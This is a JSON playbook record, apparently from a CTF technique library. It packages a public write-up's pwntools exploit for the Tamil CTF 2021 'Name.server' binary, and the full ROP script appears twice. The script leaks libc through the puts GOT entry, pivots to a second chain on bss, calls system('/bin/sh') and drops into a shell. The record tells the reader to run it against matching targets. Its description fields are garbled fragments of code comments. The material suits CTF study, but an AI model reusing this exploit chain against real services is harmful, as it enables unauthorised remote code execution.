@@ -1,0 +1,158 @@
+{
+  "id": "nobodyisnobody-write-ups-42f93ed58ea6",
+  "technique_id": "TECH-10B446C7F9A68531",
+  "name": "working.exploit",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "rop",
+  "platform": "Tamil.CTF.2021",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "!/usr/bin/env python -*- coding: utf-8 -*- we dump puts got entry, then wait for a second rop payload that we put on bss, then pivot to it receive puts got entry value, and calculate libc base with it",
+  "concept": "!/usr/bin/env python -*- coding: utf-8 -*- we dump puts got entry, then wait for a second rop payload that we put on bss, then pivot to it receive puts got entry value, and calculate libc base with it",
+  "objective": "Use the documented working.exploit script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "working.exploit",
+    "binary_exploitation",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "nobodyisnobody/write-ups",
+    "url": "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/Tamil.CTF.2021/pwn/Name.server/working.exploit.py",
+    "author": "nobodyisnobody",
+    "license": "not stated",
+    "path": "Tamil.CTF.2021/pwn/Name.server/working.exploit.py",
+    "commit": "b9cec85168dd73a9e9329b44420024c64f48b8c1",
+    "retrieved_at": "2026-11-26T14:01:38.609723+00:00",
+    "content_sha256": "83f25fb581b40f9e89c683657f30cc853170012e81c894a1db8ff095c94ea028",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "eff4fe77b2d970a179986b79b0b15ad977b364f01862b1ab526c8825f34cd1a7",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/Tamil.CTF.2021/pwn/Name.server/working.exploit.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/Tamil.CTF.2021/pwn/Name.server/working.exploit.py"
+  ],
+  "source_repository": "nobodyisnobody/write-ups",
+  "author": "nobodyisnobody",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T14:01:38.609748+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "working.exploit",
+      "binary_exploitation",
+      "Python"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python -*- coding: utf-8 -*- we dump puts got entry, then wait for a second rop payload that we put on bss, then pivot to it receive puts got entry value, and calculate libc base with it",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "working-exploit",
+      "phase": "exploitation",
+      "title": "working.exploit",
+      "action": "Run the documented working.exploit script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'error'\n\nexe = ELF('./name-serv')\nlibc = ELF('./libc.so.6')\nrop = ROP(exe)\n\nhost, port = \"{target_ip}\", \"9001\"\n\nif args.REMOTE:\n  p = remote(host,port)\nelse:\n  p = process(exe.path)\n\nbuff = exe.bss(0xc00) & 0xfffffffffffffff0\t\t\t# a buffer on bss\n\n# we dump puts got entry, then wait for a second rop payload that we put on bss, then pivot to it\nrop.puts(exe.got['puts'])\nrop.ret2csu(0,buff,0x100,call=exe.got['read'], rbp=(buff-8))\nrop.call(rop.find_gadget(['leave','ret']))\n\np.sendlineafter('name: ', b'A'*0x28+rop.chain())\n\n# receive puts got entry value, and calculate libc base with it\nlibc.address = u64(p.recvuntil('\\n',drop=True).ljust(8,b'\\x00')) - 0x875a0\nprint('libc base = '+hex(libc.address))\n\n# send a onegadget address as the rop second payload\nrop2 = ROP(exe)\nrop2.call(libc.symbols['system'], [buff+24])\nrop2.raw(u64('/bin/sh\\x00'))\np.send(rop2.chain())\n\n# and we got shell\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python -*- coding: utf-8 -*- we dump puts got entry, then wait for a second rop payload that we put on bss, then pivot to it receive puts got entry value, and calculate libc base with it",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "working-exploit",
+      "phase": "exploitation",
+      "title": "working.exploit",
+      "action": "Run the documented working.exploit script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'error'\n\nexe = ELF('./name-serv')\nlibc = ELF('./libc.so.6')\nrop = ROP(exe)\n\nhost, port = \"{target_ip}\", \"9001\"\n\nif args.REMOTE:\n  p = remote(host,port)\nelse:\n  p = process(exe.path)\n\nbuff = exe.bss(0xc00) & 0xfffffffffffffff0\t\t\t# a buffer on bss\n\n# we dump puts got entry, then wait for a second rop payload that we put on bss, then pivot to it\nrop.puts(exe.got['puts'])\nrop.ret2csu(0,buff,0x100,call=exe.got['read'], rbp=(buff-8))\nrop.call(rop.find_gadget(['leave','ret']))\n\np.sendlineafter('name: ', b'A'*0x28+rop.chain())\n\n# receive puts got entry value, and calculate libc base with it\nlibc.address = u64(p.recvuntil('\\n',drop=True).ljust(8,b'\\x00')) - 0x875a0\nprint('libc base = '+hex(libc.address))\n\n# send a onegadget address as the rop second payload\nrop2 = ROP(exe)\nrop2.call(libc.symbols['system'], [buff+24])\nrop2.raw(u64('/bin/sh\\x00'))\np.send(rop2.chain())\n\n# and we got shell\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T14:01:39.051974+00:00",
+  "updated_at": "2026-11-26T14:01:39.051989+00:00"
+}
